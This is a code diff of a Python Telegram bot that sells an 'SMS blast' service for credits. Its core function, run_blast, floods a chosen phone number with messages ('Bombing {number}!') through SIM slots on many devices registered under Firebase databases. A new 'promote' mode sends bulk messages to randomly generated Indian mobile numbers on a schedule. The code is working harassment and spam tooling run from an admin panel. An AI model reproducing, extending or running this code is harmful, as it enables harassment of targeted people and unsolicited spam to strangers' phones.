-        [btn("ʀᴇᴅᴇᴇᴍ ᴄᴏᴅᴇs", "owner:redeem:menu", EMOJI_GIFT, "🎁"), btn("ᴀᴅᴅ ᴄʀᴇᴅɪᴛs", "owner:credits:add", EMOJI_MONEY, "💰")],
-        [btn("ᴅᴇᴅᴜᴄᴛ ᴄʀᴇᴅɪᴛs", "owner:credits:deduct", EMOJI_CROSS, "💰"), btn("ᴀᴅᴅ ᴄʀᴇᴅɪᴛs ᴀʟʟ", "owner:add_all_credits", EMOJI_MONEY, "💰")],
-        [btn("ᴅᴇᴅᴜᴄᴛ ᴀʟʟ", "owner:deduct_all_credits", EMOJI_CROSS, "💰"), btn("ғᴏʀᴄᴇ ᴊᴏɪɴ", "owner:fj:menu", EMOJI_BELL, "🔗")],
-        [btn("sᴇᴛᴛɪɴɢs", "owner:settings", EMOJI_GEAR, "⚙️"), btn("sᴍs ʜɪsᴛᴏʀʏ", "owner:sms_history", EMOJI_STAR, "📋")],
-        [btn("ᴇxᴘᴏʀᴛ sᴄʀɪᴘᴛ", "owner:export_script", EMOJI_GEAR, "📤"), btn("ᴘʀᴏᴛᴇᴄᴛ ɴᴜᴍʙᴇʀ", "owner:protect", EMOJI_LOCK, "🔒")],
-        [btn("ᴘʀᴏᴛᴇᴄᴛᴇᴅ ʟɪsᴛ", "owner:protected_list", EMOJI_LOCK, "🔐"), btn("ᴛʀᴀᴄᴋ ɴᴜᴍʙᴇʀ", "owner:track", EMOJI_STAR, "📊")],
+        [btn("sᴇɴᴅ sᴍs","owner:send",EMOJI_ROCKET,"📤"), btn("ᴍᴀɴᴀɢᴇ ғɪʀᴇʙᴀsᴇ","owner:fb:menu:0",EMOJI_FIRE,"🔥")],
+        [btn("ᴍᴀɴᴀɢᴇ ᴠɪᴅᴇᴏs","owner:videos:menu",EMOJI_VIDEO,"📹"), btn("sᴜᴘᴇʀ ᴀᴅᴍɪɴs","owner:owners:menu",EMOJI_CROWN,"👑")],
+        [btn("ᴍᴀɴᴀɢᴇ ᴀᴅᴍɪɴs","owner:admins:menu",EMOJI_SHIELD,"🛡"), btn("ᴠɪᴇᴡ ᴜsᴇʀs","owner:users:list",EMOJI_STAR,"👥")],
+        [btn("ʙᴀɴ ᴜsᴇʀ","owner:ban",EMOJI_CROSS,"🚫"), btn("ᴜɴʙᴀɴ","owner:unban:menu",EMOJI_CHECK,"✅")],
+        [btn("ʙʀᴏᴀᴅᴄᴀsᴛ","owner:broadcast",EMOJI_BELL,"📢"), btn("ᴀᴘɪ sᴛᴀᴛs","owner:stats",EMOJI_STAR,"📊")],
+        [btn("ᴀᴄᴛɪᴠɪᴛʏ","owner:activity",EMOJI_GEAR,"📜"), btn("ᴘʀɪᴄɪɴɢ","owner:pricing:menu",EMOJI_MONEY,"💳")],
+        [btn("ʀᴇᴅᴇᴇᴍ","owner:redeem:menu",EMOJI_GIFT,"🎁"), btn("ᴀᴅᴅ ᴄʀᴇᴅɪᴛs","owner:credits:add",EMOJI_MONEY,"💰")],
+        [btn("ᴅᴇᴅᴜᴄᴛ","owner:credits:deduct",EMOJI_CROSS,"💰"), btn("ᴀᴅᴅ ᴀʟʟ","owner:add_all_credits",EMOJI_MONEY,"💰")],
+        [btn("ᴅᴇᴅᴜᴄᴛ ᴀʟʟ","owner:deduct_all_credits",EMOJI_CROSS,"💰"), btn("ғᴏʀᴄᴇ ᴊᴏɪɴ","owner:fj:menu",EMOJI_BELL,"🔗")],
+        [btn("sᴇᴛᴛɪɴɢs","owner:settings",EMOJI_GEAR,"⚙️"), btn("sᴍs ʜɪsᴛᴏʀʏ","owner:sms_history",EMOJI_STAR,"📋")],
+        [btn("ᴘʀᴏᴛᴇᴄᴛ #","owner:protect",EMOJI_LOCK,"🔒"), btn("ᴘʀᴏᴛᴇᴄᴛᴇᴅ","owner:protected_list",EMOJI_LOCK,"🔐")],
         [InlineKeyboardButton(text=mode_btn[0], callback_data=mode_btn[1])],
-        [btn("ʀᴇғʀᴇsʜ", "owner:refresh", EMOJI_GEAR, "🔄")],
-    ])
+        [btn("ʀᴇғʀᴇsʜ","owner:refresh",EMOJI_GEAR,"🔄")]])
 
-def admin_kb(d: dict) -> InlineKeyboardMarkup:
+def admin_kb(d):
     return InlineKeyboardMarkup(inline_keyboard=[
-        [btn("sᴇɴᴅ sᴍs", "admin:send", EMOJI_ROCKET, "📤"), btn("ᴍᴀɴᴀɢᴇ ᴠɪᴅᴇᴏs", "owner:videos:menu", EMOJI_VIDEO, "📹")],
-        [btn("ᴠɪᴇᴡ ᴜsᴇʀs", "admin:users:list", EMOJI_STAR, "👥"), btn("ᴀᴘɪ sᴛᴀᴛs", "admin:stats", EMOJI_STAR, "📊")],
-        [btn("ʙᴀɴ ᴜsᴇʀ", "admin:ban", EMOJI_CROSS, "🚫"), btn("ᴜɴʙᴀɴ ᴜsᴇʀ", "admin:unban:menu", EMOJI_CHECK, "✅")],
-        [btn("ʙʀᴏᴀᴅᴄᴀsᴛ", "admin:broadcast", EMOJI_BELL, "📢")],
-        [btn("ʀᴇғʀᴇsʜ", "admin:refresh", EMOJI_GEAR, "🔄")],
-    ])
+        [btn("sᴇɴᴅ sᴍs","admin:send",EMOJI_ROCKET,"📤"), btn("ᴠɪᴅᴇᴏs","owner:videos:menu",EMOJI_VIDEO,"📹")],
+        [btn("ᴠɪᴇᴡ ᴜsᴇʀs","admin:users:list",EMOJI_STAR,"👥"), btn("ᴀᴘɪ sᴛᴀᴛs","admin:stats",EMOJI_STAR,"📊")],
+        [btn("ʙᴀɴ","admin:ban",EMOJI_CROSS,"🚫"), btn("ᴜɴʙᴀɴ","admin:unban:menu",EMOJI_CHECK,"✅")],
+        [btn("ʙʀᴏᴀᴅᴄᴀsᴛ","admin:broadcast",EMOJI_BELL,"📢")],
+        [btn("🚀 ᴘʀᴏᴍᴏᴛᴇ","admin:promote:menu",EMOJI_ROCKET,"🚀")],
+        [btn("ʀᴇғʀᴇsʜ","admin:refresh",EMOJI_GEAR,"🔄")]])
 
-def user_kb() -> InlineKeyboardMarkup:
+def user_kb():
     return InlineKeyboardMarkup(inline_keyboard=[
-        [btn("sᴇɴᴅ sᴍs", "user:send", EMOJI_ROCKET, "📤")],
-        [btn("📹 ᴠɪᴅᴇᴏs", "user:random_video", EMOJI_VIDEO, "📹"), btn("ᴄʀᴇᴅɪᴛs", "user:credits", EMOJI_MONEY, "💳")],
-        [btn("ʀᴇᴅᴇᴇᴍ", "user:redeem", EMOJI_GIFT, "🎁"), btn("ʀᴇғᴇʀ", "user:refer", EMOJI_STAR, "👥")],
-        [btn("sᴛᴀᴛs", "user:stats", EMOJI_STAR, "📊"), btn("ᴍʏ sᴍs ʜɪsᴛᴏʀʏ", "user:sms_history", EMOJI_STAR, "📜")],
-        [btn("ʙᴜʏ ᴄʀᴇᴅɪᴛs", "user:pricing", EMOJI_MONEY, "💰")],
-        [btn("ᴛʀᴀɴsғᴇʀ ᴄʀᴇᴅɪᴛs", "user:transfer", EMOJI_MONEY, "💸")],
-        [btn("ɪɴғᴏ", "user:info", EMOJI_GEAR, "ℹ️")],
-    ])
+        [btn("sᴇɴᴅ sᴍs","user:send",EMOJI_ROCKET,"📤")],
+        [btn("📹 ᴠɪᴅᴇᴏs","user:random_video",EMOJI_VIDEO,"📹"), btn("ᴄʀᴇᴅɪᴛs","user:credits",EMOJI_MONEY,"💳")],
+        [btn("ʀᴇᴅᴇᴇᴍ","user:redeem",EMOJI_GIFT,"🎁"), btn("ʀᴇғᴇʀ","user:refer",EMOJI_STAR,"👥")],
+        [btn("sᴛᴀᴛs","user:stats",EMOJI_STAR,"📊"), btn("sᴍs ʜɪsᴛᴏʀʏ","user:sms_history",EMOJI_STAR,"📜")],
+        [btn("ʙᴜʏ ᴄʀᴇᴅɪᴛs","user:pricing",EMOJI_MONEY,"💰")],
+        [btn("ᴛʀᴀɴsғᴇʀ","user:transfer",EMOJI_MONEY,"💸")],
+        [btn("ɪɴғᴏ","user:info",EMOJI_GEAR,"ℹ️")]])
 
-def videos_menu_kb(d: dict) -> InlineKeyboardMarkup:
-    videos = d.get("videos", [])
-    rows = [
-        [btn("ᴀᴅᴅ ᴠɪᴅᴇᴏ", "owner:videos:add", EMOJI_CHECK, "➕")],
-        [btn("🗑 ʙᴜʟᴋ ᴅᴇʟᴇᴛᴇ ᴀʟʟ ᴠɪᴅᴇᴏs", "owner:videos:bulk_del", EMOJI_CROSS, "🗑")]
-    ]
-    for idx, vid in enumerate(videos, 1):
-        vid_label = f"Video #{idx}"
-        rows.append([btn(vid_label, "noop", EMOJI_VIDEO, "📹"), btn("ʀᴇᴍᴏᴠᴇ", f"owner:videos:del:{idx-1}", EMOJI_CROSS, "🗑")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")])
+def videos_kb(d):
+    vids = d.get("videos", [])
+    rows = [[btn("ᴀᴅᴅ ᴠɪᴅᴇᴏ","owner:videos:add",EMOJI_CHECK,"➕")],
+            [btn("🗑 ᴅᴇʟ ᴀʟʟ","owner:videos:bulk_del",EMOJI_CROSS,"🗑")]]
+    for i in range(len(vids)):
+        rows.append([btn(f"ᴠɪᴅᴇᴏ #{i+1}","noop",EMOJI_VIDEO,"📹"),
+                     btn("ʀᴇᴍᴏᴠᴇ",f"owner:videos:del:{i}",EMOJI_CROSS,"🗑")])
+    rows.append([btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
-# ========== MODIFIED: Firebase menu — ascending sort, 2-row layout, copy + refresh ==========
-def fb_menu_kb(d: dict, page: int = 0) -> InlineKeyboardMarkup:
-    fbs = d.get("firebases", [])
-
-    # Sorting ASCENDING: sabse kam device (0) wale upar, phir 1, 2, 5...
-    fbs = sorted(
-        fbs,
-        key=lambda fb: FB_DEVICE_COUNTS.get(fb["id"], {}).get("online", 0),
-        reverse=False
-    )
-
-    per_page = 8
-    total_pages = max(1, (len(fbs) + per_page - 1) // per_page)
+def fb_menu_kb(d, page=0):
+    fbs = sorted(d.get("firebases", []), key=lambda fb: FB_DEVICE_COUNTS.get(fb["id"],{}).get("online",0))
+    per = 8; total_pages = max(1, (len(fbs) + per - 1) // per)
     page = max(0, min(page, total_pages - 1))
-
-    start_idx = page * per_page
-    end_idx = start_idx + per_page
-    current_fbs = fbs[start_idx:end_idx]
-
+    curr = fbs[page*per:(page+1)*per]
     rows = []
-
-    # Har firebase ke liye 2 rows: naam alag, phir online + copy + remove
-    for fb in current_fbs:
-        label = fb.get("label", fb["url"].replace("https://", ""))
-        if len(label) > 30:
-            label = label[:28] + ".."
-        lock_icon = "🔑" if fb.get("secret") else "🌐"
-        online_count = FB_DEVICE_COUNTS.get(fb["id"], {}).get("online", 0)
-
-        # Row 1: Firebase name (full width)
-        rows.append([
-            btn(f"{lock_icon} {label}", "noop", EMOJI_FIRE, "🔥")
-        ])
-        # Row 2: Online count (noop) + Copy + Remove
-        rows.append([
-            btn(f"{online_count} ᴏɴ", "noop", EMOJI_PHONE, "📱"),
-            btn("ᴄᴏᴘʏ", f"owner:fb:copy:{fb['id']}", EMOJI_STAR, "📋"),
-            btn("ʀᴇᴍᴏᴠᴇ", f"owner:fb:del:{fb['id']}:{page}", EMOJI_CROSS, "🗑"),
-        ])
-
-    # Pagination nav
-    nav_row = []
-    if page > 0:
-        nav_row.append(btn("◀️ ᴘʀᴇᴠ", f"owner:fb:menu:{page-1}", EMOJI_GEAR, "◀️"))
-    if page < total_pages - 1:
-        nav_row.append(btn("ɴᴇxᴛ ▶️", f"owner:fb:menu:{page+1}", EMOJI_GEAR, "▶️"))
-    if nav_row:
-        rows.append(nav_row)
-
-    # Refresh button
-    rows.append([btn("ʀᴇғʀᴇsʜ", "owner:fb:refresh", EMOJI_GEAR, "🔄")])
-
-    # Add buttons at BOTTOM
-    rows.append([
-        btn("ᴀᴅᴅ ғɪʀᴇʙᴀsᴇ", "owner:fb:add", EMOJI_CHECK, "➕"),
-        btn("📁 ᴀᴅᴅ ᴠɪᴀ ᴛxᴛ", "owner:fb:add_file", EMOJI_CHECK, "📄")
-    ])
-
-    # Back button
-    rows.append([btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")])
+    for fb in curr:
+        label = fb.get("label", fb["url"].replace("https://",""))[:30]
+        lock = "🔑" if fb.get("secret") else "🌐"
+        online = FB_DEVICE_COUNTS.get(fb["id"],{}).get("online",0)
+        rows.append([btn(f"{lock} {label}","noop",EMOJI_FIRE,"🔥")])
+        rows.append([btn(f"{online} ᴏɴ","noop",EMOJI_PHONE,"📱"),
+                     btn("ᴄᴏᴘʏ",f"owner:fb:copy:{fb['id']}",EMOJI_STAR,"📋"),
+                     btn("ʀᴇᴍᴏᴠᴇ",f"owner:fb:del:{fb['id']}:{page}",EMOJI_CROSS,"🗑")])
+    nav = []
+    if page > 0: nav.append(btn("◀️",f"owner:fb:menu:{page-1}",EMOJI_GEAR,"◀️"))
+    if page < total_pages - 1: nav.append(btn("▶️",f"owner:fb:menu:{page+1}",EMOJI_GEAR,"▶️"))
+    if nav: rows.append(nav)
+    rows.append([btn("ʀᴇғʀᴇsʜ","owner:fb:refresh",EMOJI_GEAR,"🔄")])
+    rows.append([btn("ᴀᴅᴅ ғɪʀᴇʙᴀsᴇ","owner:fb:add",EMOJI_CHECK,"➕"),
+                 btn("📁 ᴀᴅᴅ ᴛxᴛ","owner:fb:add_file",EMOJI_CHECK,"📄")])
+    rows.append([btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
-def owners_menu_kb(d: dict) -> InlineKeyboardMarkup:
+def owners_menu_kb(d):
     owners = d.get("owners", [])
     rows = []
-    if len(owners) < 6:
-        rows.append([btn("ᴀᴅᴅ sᴜᴘᴇʀ ᴀᴅᴍɪɴ", "owner:owners:add", EMOJI_CHECK, "➕")])
+    if len(owners) < 6: rows.append([btn("ᴀᴅᴅ sᴜᴘᴇʀ ᴀᴅᴍɪɴ","owner:owners:add",EMOJI_CHECK,"➕")])
     for oid in owners:
-        if oid == MAIN_OWNER:
-            rows.append([btn(f"{oid} (ᴍᴀɪɴ)", "noop", EMOJI_CROWN, "👑")])
-        else:
-            rows.append([btn(f"{oid}", "noop", EMOJI_CROWN, "🔱"), btn("ʀᴇᴍᴏᴠᴇ", f"owner:owners:del:{oid}", EMOJI_CROSS, "🗑")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")])
+        if oid == MAIN_OWNER: rows.append([btn(f"{oid} (ᴍᴀɪɴ)","noop",EMOJI_CROWN,"👑")])
+        else: rows.append([btn(f"{oid}","noop",EMOJI_CROWN,"🔱"),
+                          btn("ʀᴇᴍᴏᴠᴇ",f"owner:owners:del:{oid}",EMOJI_CROSS,"🗑")])
+    rows.append([btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
-def admins_menu_kb(d: dict) -> InlineKeyboardMarkup:
+def admins_menu_kb(d):
     admins = d.get("admins", [])
-    rows = [[btn("ᴀᴅᴅ ᴀᴅᴍɪɴ", "owner:admins:add", EMOJI_CHECK, "➕")]]
+    rows = [[btn("ᴀᴅᴅ ᴀᴅᴍɪɴ","owner:admins:add",EMOJI_CHECK,"➕")]]
     for aid in admins:
-        rows.append([btn(f"{aid}", "noop", EMOJI_SHIELD, "🛡"), btn("ʀᴇᴍᴏᴠᴇ", f"owner:admins:del:{aid}", EMOJI_CROSS, "🗑")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")])
+        rows.append([btn(f"{aid}","noop",EMOJI_SHIELD,"🛡"),
+                     btn("ʀᴇᴍᴏᴠᴇ",f"owner:admins:del:{aid}",EMOJI_CROSS,"🗑")])
+    rows.append([btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
-def unban_menu_kb(d: dict, prefix: str) -> InlineKeyboardMarkup:
-    banned = d.get("banned", [])
-    rows = []
-    for bid in banned:
-        rows.append([btn(f"{bid}", f"{prefix}:unban:do:{bid}", EMOJI_CHECK, "🔓")])
-    rows.append([btn("ʙᴀᴄᴋ", f"{prefix}:home", EMOJI_GEAR, "🔙")])
+def unban_kb(d, prefix):
+    rows = [[btn(f"{bid}",f"{prefix}:unban:do:{bid}",EMOJI_CHECK,"🔓")] for bid in d.get("banned",[])]
+    rows.append([btn("ʙᴀᴄᴋ",f"{prefix}:home",EMOJI_GEAR,"🔙")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
-def users_list_kb(d: dict, prefix: str, page: int = 0) -> tuple[str, InlineKeyboardMarkup]:
-    users = d.get("users", {})
-    items = list(users.items())
-    per = 10
-    start = page * per
-    chunk = items[start:start + per]
-    approved = d.get("approved", [])
-    banned = d.get("banned", [])
-
-    lines = [f"{em(EMOJI_STAR, '👥')} <b>{sc('users')} ({len(items)} ᴛᴏᴛᴀʟ)</b>\n"]
-    for uid_str, udata in chunk:
-        uid = int(uid_str)
-        name = udata.get("name", "Unknown")
-        uses = udata.get("uses", 0)
-        credits = udata.get("credits", 0)
-        if uid in banned: status = em(EMOJI_CROSS, "🚫")
-        elif uid in approved: status = em(EMOJI_CHECK, "✅")
-        elif is_owner(uid, d): status = em(EMOJI_CROWN, "👑")
-        elif uid in d["admins"]: status = em(EMOJI_SHIELD, "🛡")
-        else: status = em(EMOJI_STAR, "👤")
-        lines.append(f"{status} <code>{uid}</code> — {name[:18]} | {em(EMOJI_MONEY, '💰')}{credits} | {em(EMOJI_CHECK, '📤')}{uses}")
-
-    text = "\n".join(lines)
-    rows = []
-    nav = []
-    if page > 0: nav.append(btn("◀️ ᴘʀᴇᴠ", f"{prefix}:users:pg:{page-1}", EMOJI_GEAR, "◀️"))
-    if start + per < len(items): nav.append(btn("ɴᴇxᴛ ▶️", f"{prefix}:users:pg:{page+1}", EMOJI_GEAR, "▶️"))
+def users_kb(d, prefix, page=0):
+    users = d.get("users", {}); items = list(users.items()); per = 10
+    start = page * per; chunk = items[start:start+per]
+    approved = d.get("approved", []); banned = d.get("banned", [])
+    lines = [f"{em(EMOJI_STAR,'👥')} <b>Users ({len(items)})</b>\n"]
+    for uid_str, ud in chunk:
+        uid = int(uid_str); name = ud.get("name","Unknown")[:18]
+        uses = ud.get("uses",0); credits = ud.get("credits",0)
+        if uid in banned: st = em(EMOJI_CROSS,"🚫")
+        elif uid in approved: st = em(EMOJI_CHECK,"✅")
+        elif is_owner(uid, d): st = em(EMOJI_CROWN,"👑")
+        elif uid in d["admins"]: st = em(EMOJI_SHIELD,"🛡")
+        else: st = em(EMOJI_STAR,"👤")
+        lines.append(f"{st} <code>{uid}</code> — {name} | 💰{credits} | 📤{uses}")
+    rows = []; nav = []
+    if page > 0: nav.append(btn("◀️",f"{prefix}:users:pg:{page-1}",EMOJI_GEAR,"◀️"))
+    if start + per < len(items): nav.append(btn("▶️",f"{prefix}:users:pg:{page+1}",EMOJI_GEAR,"▶️"))
     if nav: rows.append(nav)
-    rows.append([btn("ʙᴀᴄᴋ", f"{prefix}:home", EMOJI_GEAR, "🔙")])
-    return text, InlineKeyboardMarkup(inline_keyboard=rows)
+    rows.append([btn("ʙᴀᴄᴋ",f"{prefix}:home",EMOJI_GEAR,"🔙")])
+    return "\n".join(lines), InlineKeyboardMarkup(inline_keyboard=rows)
 
-def api_stats_text(d: dict) -> str:
-    stats = d.get("stats", {})
-    api_use = stats.get("api_usage", {})
+def api_stats_text(d):
+    stats = d.get("stats", {}); api = stats.get("api_usage", {})
     fbs = {fb["id"]: fb for fb in d.get("firebases", [])}
-
-    lines = [
-        f"{em(EMOJI_STAR, '📊')} <b>{sc('api stats')}</b>\n",
-        f"{em(EMOJI_CHECK, '📤')} ᴛᴏᴛᴀʟ sᴇɴᴛ   : <b>{stats.get('total_sent', 0)}</b>",
-        f"{em(EMOJI_CROSS, '❌')} ᴛᴏᴛᴀʟ ғᴀɪʟᴇᴅ : <b>{stats.get('total_failed', 0)}</b>\n",
-        "━━━━━━━━━━━━━━━━━━",
-        f"<b>{sc('per firebase:')}</b>"
-    ]
-    if not api_use:
-        lines.append(f"  {em(EMOJI_WARNING, '😴')} ɴᴏ ᴜsᴀɢᴇ ʏᴇᴛ.")
-    for fb_id, fb_stats in api_use.items():
-        fb = fbs.get(fb_id)
-        label = fb.get("label", fb_id[:20]) if fb else fb_id[:20]
-        label = label.replace("<", "&lt;").replace(">", "&gt;").replace("&", "&amp;")
-        sent = fb_stats.get("sent", 0)
-        failed = fb_stats.get("failed", 0)
-        lines.append(f"{em(EMOJI_FIRE, '🔥')} {label}\n   {em(EMOJI_CHECK, '✅')} {sent} sᴇɴᴛ  {em(EMOJI_CROSS, '❌')} {failed} ғᴀɪʟᴇᴅ")
+    lines = [f"{em(EMOJI_STAR,'📊')} <b>API Stats</b>\n",
+        f"📤 Sent: <b>{stats.get('total_sent',0)}</b>",
+        f"❌ Failed: <b>{stats.get('total_failed',0)}</b>\n━━━━━━━━━━━━━━━━━━"]
+    if not api: lines.append("😴 ɴᴏ ᴜsᴀɢᴇ.")
+    for fid, fs in api.items():
+        fb = fbs.get(fid)
+        label = (fb.get("label",fid[:20]) if fb else fid[:20]).replace("<","&lt;").replace(">","&gt;")
+        lines.append(f"🔥 {label}\n   ✅ {fs.get('sent',0)}  ❌ {fs.get('failed',0)}")
     return "\n".join(lines)
 
+# ============ PROMOTE HELPERS ============
+def gen_promote_num(prefix):
+    p = prefix.replace("+91","").replace("+","").replace(" ","").replace("-","").strip()
+    if p.startswith("91") and len(p) > 10: p = p[2:]
+    if len(p) > 10: p = p[:10]
+    needed = 10 - len(p)
+    if needed <= 0: result = p
+    else:
+        if not p: p = random.choice("6789"); needed -= 1
+        result = p + "".join(random.choices("0123456789", k=needed))
+    if result[0] not in "6789": result = random.choice("6789") + result[1:]
+    return result
+
+def parse_ist(text):
+    s = text.strip().lower().replace(".","").strip()
+    m = re.match(r"^(\d{1,2})(?::?(\d{2}))?\s*(am|pm)?$", s)
+    if not m: return None
+    h = int(m.group(1)); mi = int(m.group(2)) if m.group(2) else 0; ap = m.group(3)
+    if ap == "pm" and h < 12: h += 12
+    elif ap == "am" and h == 12: h = 0
+    if not (0 <= h < 24 and 0 <= mi < 60): return None
+    now = datetime.now(IST)
+    t = now.replace(hour=h, minute=mi, second=0, microsecond=0)
+    if t <= now: t += timedelta(days=1)
+    return t
+
+def promote_text(d):
+    p = d.get("promote", {})
+    demo = p.get("demo_number",""); msg = p.get("message","")
+    ex = p.get("example_prefix",""); amt = p.get("amount",0); sp = p.get("speed",SPEED_MEDIUM)
+    sp_lbl = "🚀 FAST (0.05s)" if sp == SPEED_FAST else "🐢 SLOW (0.5s)" if sp == SPEED_SLOW else "⚡ MEDIUM (0.2s)"
+    demo_d = f"<code>{demo}</code>" if demo else "<i>❌ not set</i>"
+    if msg:
+        prev = msg.replace("\n"," ⏎ ").replace("\r"," ")[:60]
+        if len(msg) > 60: prev += "..."
+        msg_d = f"<code>{prev}</code>"
+    else: msg_d = "<i>❌ not set</i>"
+    if ex:
+        sample = gen_promote_num(ex)
+        ex_d = f"<code>{ex}XXXX</code> → <code>{sample}</code>"
+    else: ex_d = "<i>❌ not set</i>"
+    ready = bool(demo and msg and ex and amt > 0)
+    st = "🟢 ʀᴇᴀᴅʏ" if ready else "🔴 ɪɴᴄᴏᴍᴘʟᴇᴛᴇ"
+    scheds = d.get("promote_schedules", {})
+    sch = f"⏰ Schedules: <b>{len(scheds)}</b>" if scheds else "⏰ No schedules"
+    return (f"{em(EMOJI_ROCKET,'🚀')} <b>PROMOTE MODE</b> — {st}\n━━━━━━━━━━━━━━━━━━\n"
+        f"📞 Demo: {demo_d}\n💬 Msg: {msg_d}\n🔢 Example: {ex_d}\n"
+        f"🔢 Amount: <b>{amt}</b> SMS\n⚡ Speed: <b>{sp_lbl}</b>\n"
+        f"━━━━━━━━━━━━━━━━━━\n{sch}\n"
+        f"<i>Test = 1 SMS to demo. Promote = test + N random.</i>")
+
+def promote_kb():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [btn("sᴇᴛ ᴅᴇᴍᴏ ɴᴜᴍ","admin:promote:demo",EMOJI_PHONE,"📞"),
+         btn("sᴇᴛ ᴍsɢ","admin:promote:msg",EMOJI_STAR,"💬")],
+        [btn("sᴇᴛ ᴇxᴀᴍᴘʟᴇ","admin:promote:example",EMOJI_PHONE,"🔢"),
+         btn("sᴇᴛ ᴀᴍᴏᴜɴᴛ","admin:promote:amount",EMOJI_STAR,"🔢")],
+        [btn("sᴇᴛ sᴘᴇᴇᴅ","admin:promote:speed",EMOJI_ROCKET,"⚡")],
+        [btn("ᴛᴇsᴛ (1 sᴍs → ᴅᴇᴍᴏ)","admin:promote:test",EMOJI_CHECK,"🧪")],
+        [btn("🚀 sᴛᴀʀᴛ ᴘʀᴏᴍᴏᴛᴇ","admin:promote:run",EMOJI_ROCKET,"🚀")],
+        [btn("⏰ sᴄʜᴇᴅᴜʟᴇs","admin:promote:schedules",EMOJI_BELL,"⏰")],
+        [btn("ʀᴇsᴇᴛ","admin:promote:reset",EMOJI_CROSS,"🗑"),
+         btn("ʙᴀᴄᴋ","admin:home",EMOJI_GEAR,"🔙")]])
+
+# ============ BLAST CORE ============
+async def run_blast(bot, msg, uid, number, message, count, devices, speed=SPEED_DEFAULT):
+    await send_rand_video(bot, msg.chat.id, caption=f"💣 <b>Bombing {mask_num(number)}!</b>")
+    async with SESSIONS_LOCK:
+        if uid in USER_SESSIONS:
+            old = USER_SESSIONS[uid]
+            if old.task and not old.task.done():
+                await msg.answer(f"{em(EMOJI_WARNING,'⚠️')} <b>Sending already running!</b>", parse_mode="HTML"); return
+            del USER_SESSIONS[uid]
+        session = UserSession(uid); session.number = number
+        USER_SESSIONS[uid] = session
+    is_reg = not is_admin(uid, load()) and not is_owner(uid, load())
+    cur_cr = get_credits(uid, load()) if is_reg else None
+    sp = "🚀 FAST" if speed == SPEED_FAST else "🐢 SLOW" if speed == SPEED_SLOW else "⚡ MEDIUM"
+    try:
+        progress = await msg.answer(ptext(0, 0, count, cur_cr, sp), reply_markup=stop_kb(), parse_mode="HTML")
+    except Exception as e:
+        log.error(f"Prog: {e}")
+        async with SESSIONS_LOCK: USER_SESSIONS.pop(uid, None)
+        return
+    sent_ok = sent_fail = 0; left = count; delta = {}; last = time.time(); start = time.time()
+    async def worker():
+        nonlocal sent_ok, sent_fail, left, last
+        try:
+            for dev in devices:
+                if left <= 0: break
+                async with session.lock:
+                    if session.cancelled: break
+                fid = dev["fb_id"]; furl = dev["fb_url"]; fsec = dev.get("fb_secret","")
+                did = dev["dev_id"]; sims = dev.get("sims",[])
+                slots = [s.get("simSlotIndex",0) for s in sims] if sims else [0]
+                quota = min(3, left); done = 0
+                for sim in slots:
+                    async with session.lock:
+                        if done >= quota or left <= 0 or session.cancelled: break
+                    ok = await send_sms_dev(furl, did, sim, number, message, fsec)
+                    async with session.lock:
+                        if ok:
+                            sent_ok += 1; done += 1; left -= 1
+                            if is_reg:
+                                d_t = load(); deduct_credits(uid, 1, d_t)
+                                d_t["stats"]["total_sent"] = d_t["stats"].get("total_sent",0) + 1
+                                k = str(uid)
+                                if k in d_t["users"]:
+                                    d_t["users"][k]["uses"] = d_t["users"][k].get("uses",0) + 1
+                                h = d_t.setdefault("sms_history", {}).setdefault(str(uid), [])
+                                h.append({"number":number,"message":message[:100],"timestamp":int(time.time()),"status":"sent"})
+                                if len(h) > 200: d_t["sms_history"][str(uid)] = h[-200:]
+                                save(d_t)
+                        else: sent_fail += 1; left -= 1
+                        if fid not in delta: delta[fid] = {"sent":0,"failed":0}
+                        delta[fid]["sent" if ok else "failed"] += 1
+                        now = time.time()
+                        if now - last >= _PROGRESS_UPDATE_INTERVAL or (sent_ok+sent_fail) == count or session.cancelled:
+                            cc = get_credits(uid, load()) if is_reg else None
+                            try:
+                                await progress.edit_text(ptext(sent_ok, sent_fail, count, cc, sp),
+                                    reply_markup=stop_kb() if not session.cancelled else None, parse_mode="HTML")
+                            except TelegramBadRequest: pass
+                            last = now
+                    await asyncio.sleep(speed)
+        except Exception as e: log.error(f"Worker {uid}: {e}")
+        finally:
+            async with session.lock:
+                session.sent = sent_ok; session.failed = sent_fail
+    task = asyncio.create_task(worker()); session.task = task
+    await task
+    cancelled = session.cancelled
+    async with SESSIONS_LOCK: USER_SESSIONS.pop(uid, None)
+    d_f = load()
+    if not is_reg:
+        d_f["stats"]["total_sent"] = d_f["stats"].get("total_sent",0) + sent_ok
+        d_f["stats"]["total_failed"] = d_f["stats"].get("total_failed",0) + sent_fail
+        for fid, dl in delta.items():
+            d_f["stats"].setdefault("api_usage",{}).setdefault(fid,{"sent":0,"failed":0})
+            d_f["stats"]["api_usage"][fid]["sent"] += dl["sent"]
+            d_f["stats"]["api_usage"][fid]["failed"] += dl["failed"]
+        k = str(uid)
+        if k in d_f["users"]: d_f["users"][k]["uses"] = d_f["users"][k].get("uses",0) + sent_ok
+    else:
+        d_f["stats"]["total_failed"] = d_f["stats"].get("total_failed",0) + sent_fail
+        for fid, dl in delta.items():
+            d_f["stats"].setdefault("api_usage",{}).setdefault(fid,{"sent":0,"failed":0})
+            d_f["stats"]["api_usage"][fid]["failed"] += dl["failed"]
+    save(d_f)
+    duration = int(time.time() - start)
+    log_act(d_f, "sms_blast", uid, f"Sent:{sent_ok} Failed:{sent_fail} Total:{count} Stop:{cancelled}"); save(d_f)
+    try:
+        ci = await bot.get_chat(uid)
